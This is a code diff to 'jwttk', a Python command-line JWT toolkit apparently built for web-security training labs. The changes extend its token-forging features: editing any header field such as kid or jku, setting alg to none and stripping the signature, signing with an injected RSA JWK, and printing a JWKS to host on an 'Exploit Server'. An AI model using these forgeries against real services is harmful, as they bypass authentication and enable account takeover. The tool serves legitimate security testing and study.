@@ -1,4 +1,4 @@
-│#!/usr/bin/env python3
+#!/usr/bin/env python3
 """
 jwttk — JWT Toolkit & Interactive Editor
 ========================================
@@ -166,10 +166,14 @@ def sign_jwt_hmac(header: dict[str, Any], payload: dict[str, Any], secret: str) 
     return b64url_encode_bytes(sig)
 
 
-def inject_jwk_and_sign_rsa(header: dict[str, Any], payload: dict[str, Any]) -> str:
+def inject_jwk_and_sign_rsa(
+    header: dict[str, Any],
+    payload: dict[str, Any],
+) -> tuple[str, dict[str, Any], dict[str, Any]]:
     """
     Generate an ephemeral 2048-bit RSA keypair, embed its public JWK into
-    header['jwk'], and sign the JWT using RS256/RS384/RS512.
+    header['jwk'], sign the JWT using RS256/RS384/RS512, and return
+    (signature_b64, public_jwk, jwks_dict).
     """
     if not HAS_CRYPTOGRAPHY:
         raise RuntimeError(
@@ -187,18 +191,21 @@ def inject_jwk_and_sign_rsa(header: dict[str, Any], payload: dict[str, Any]) -> 
 
     jwk: dict[str, Any] = {
         "kty": "RSA",
+        "use": "sig",
+        "alg": alg,
         "e": int_to_b64url(public_numbers.e),
         "n": int_to_b64url(public_numbers.n),
     }
     if "kid" in header and header["kid"] is not None:
-        jwk["kid"] = header["kid"]
+        jwk["kid"] = str(header["kid"])
 
-    header["jwk"] = jwk
+    header["jwk"] = dict(jwk)
+    jwks: dict[str, Any] = {"keys": [dict(jwk)]}
 
     signing_input = f"{b64url_encode(header)}.{b64url_encode(payload)}".encode("ascii")
     hash_cls = RSA_ALGS[alg]
     sig = private_key.sign(signing_input, padding.PKCS1v15(), hash_cls())
-    return b64url_encode_bytes(sig)
+    return b64url_encode_bytes(sig), jwk, jwks
 
 
 def split_jwt(token: str) -> tuple[str, str, str]:
@@ -232,7 +239,7 @@ def decode_json_segment(segment: str, name: str) -> dict[str, Any]:
 
 
 def print_copyable_token(label: str, token: str, style: str = "bold green", out: Console = console) -> None:
-    """Print a JWT without side borders so terminal mouse selection copies cleanly."""
+    """Print a JWT or raw text without side borders so terminal mouse selection copies cleanly."""
     out.print(f"\n[{style}]── {label} ──[/{style}]")
     out.print(token, soft_wrap=True)
 
@@ -534,21 +541,30 @@ def render(result: InspectionResult, raw_token: str, out: Console = console) -> 
 
 def interactive_menu(result: InspectionResult, current_token: str) -> tuple[InspectionResult, str]:
     """Provide an interactive CLI loop to edit claims, sign with HMAC/RSA, and re-encode the JWT."""
+    modified_after_sign = False
+    has_signed = False
+
     while True:
         console.print()
         console.print(
             Panel(
                 "[bold cyan]1[/bold cyan] - Edit [bold]sub[/bold] in payload\n"
-                "[bold cyan]2[/bold cyan] - Edit [bold]alg[/bold] in header\n"
+                "[bold cyan]2[/bold cyan] - Edit header field ([bold]alg[/bold], [bold]kid[/bold], [bold]jku[/bold], ...)\n"
                 "[bold cyan]3[/bold cyan] - Re-run check & show updated token\n"
                 "[bold cyan]4[/bold cyan] - Sign JWT with HMAC secret (HS256/HS384/HS512)\n"
                 "[bold cyan]5[/bold cyan] - Inject JWK & sign with generated RSA key (RS256/RS384/RS512)\n"
                 "[bold cyan]0[/bold cyan] - Exit",
-                title="Interactive JWT Menu",
+                title="JWTTK Menu",
                 expand=False,
                 border_style="cyan",
             )
         )
+
+        if has_signed and modified_after_sign:
+            console.print(
+                "[bold yellow]Warning:[/bold yellow] header/payload was modified after signing — "
+                "re-run option 4 or 5 before sending the token."
+            )
 
         choice = Prompt.ask("Select an option", choices=["1", "2", "3", "4", "5", "0"], default="0")
 
@@ -557,14 +573,23 @@ def interactive_menu(result: InspectionResult, current_token: str) -> tuple[Insp
             new_sub = Prompt.ask(f"New 'sub' value (current: {current_sub!r})")
             result.payload["sub"] = new_sub
             current_token = build_jwt(result.header, result.payload, result.signature_b64)
+            if has_signed:
+                modified_after_sign = True
             console.print(f"[green]Updated payload.sub = {new_sub!r}[/green]")
             print_copyable_token("Updated JWT", current_token, style="bold green")
 
         elif choice == "2":
-            current_alg = result.header.get("alg", "<not set>")
-            new_alg = Prompt.ask(f"New 'alg' value (current: {current_alg!r}, e.g. none / HS256 / RS256)")
-            result.header["alg"] = new_alg
-            if new_alg.strip().lower() == "none":
+            field_name = Prompt.ask("Header field to edit (example: alg)").strip()
+            if not field_name:
+                console.print("[bold red]Error:[/bold red] header field name cannot be empty.")
+                continue
+
+            current_val = result.header.get(field_name, "<not set>")
+            hint = " (e.g. none / HS256 / RS256)" if field_name.lower() == "alg" else ""
+            new_val = Prompt.ask(f"New '{field_name}' value (current: {current_val!r}{hint})")
+            result.header[field_name] = new_val
+
+            if field_name.lower() == "alg" and new_val.strip().lower() == "none":
                 strip_sig = Prompt.ask(
                     "alg is 'none' — strip signature segment (recommended)?",
                     choices=["y", "n"],
@@ -572,8 +597,11 @@ def interactive_menu(result: InspectionResult, current_token: str) -> tuple[Insp
                 )
                 if strip_sig == "y":
                     result.signature_b64 = ""
+
             current_token = build_jwt(result.header, result.payload, result.signature_b64)
-            console.print(f"[green]Updated header.alg = {new_alg!r}[/green]")
+            if has_signed:
+                modified_after_sign = True
+            console.print(f"[green]Updated header.{field_name} = {new_val!r}[/green]")
             print_copyable_token("Updated JWT", current_token, style="bold green")
 
         elif choice == "3":
@@ -585,6 +613,8 @@ def interactive_menu(result: InspectionResult, current_token: str) -> tuple[Insp
             try:
                 result.signature_b64 = sign_jwt_hmac(result.header, result.payload, secret)
                 current_token = build_jwt(result.header, result.payload, result.signature_b64)
+                has_signed = True
+                modified_after_sign = False
                 console.print(f"[green]Signed JWT with {result.header.get('alg')}[/green]")
                 print_copyable_token("Signed JWT", current_token, style="bold green")
             except ValueError as e:
@@ -592,13 +622,21 @@ def interactive_menu(result: InspectionResult, current_token: str) -> tuple[Insp
 
         elif choice == "5":
             try:
-                result.signature_b64 = inject_jwk_and_sign_rsa(result.header, result.payload)
+                sig_b64, _jwk, jwks = inject_jwk_and_sign_rsa(result.header, result.payload)
+                result.signature_b64 = sig_b64
                 current_token = build_jwt(result.header, result.payload, result.signature_b64)
+                has_signed = True
+                modified_after_sign = False
                 console.print(
                     f"[green]Embedded RSA public JWK into header and signed JWT with "
                     f"{result.header.get('alg')}[/green]"
                 )
                 print_copyable_token("Forged JWK JWT", current_token, style="bold green")
+                print_copyable_token(
+                    "JWKS (paste into Exploit Server body for jku labs)",
+                    json.dumps(jwks, indent=2),
+                    style="bold cyan",
+                )
             except RuntimeError as e:
                 console.print(f"[bold red]Error:[/bold red] {e}")
 
@@ -629,7 +667,8 @@ def main() -> int:
     """Parse CLI arguments, execute inspection/menu workflow, and return exit code."""
     parser = argparse.ArgumentParser(
         description="Offline JWT toolkit & interactive editor: decode, flag risky patterns, "
-                    "edit 'sub' / 'alg', sign with HMAC, and inject JWK + RSA sign interactively."
+                    "edit 'sub' or header fields ('alg', 'kid', 'jku', ...), sign with HMAC, "
+                    "and inject JWK + RSA sign interactively."
     )
     parser.add_argument(
         "token", nargs="?",
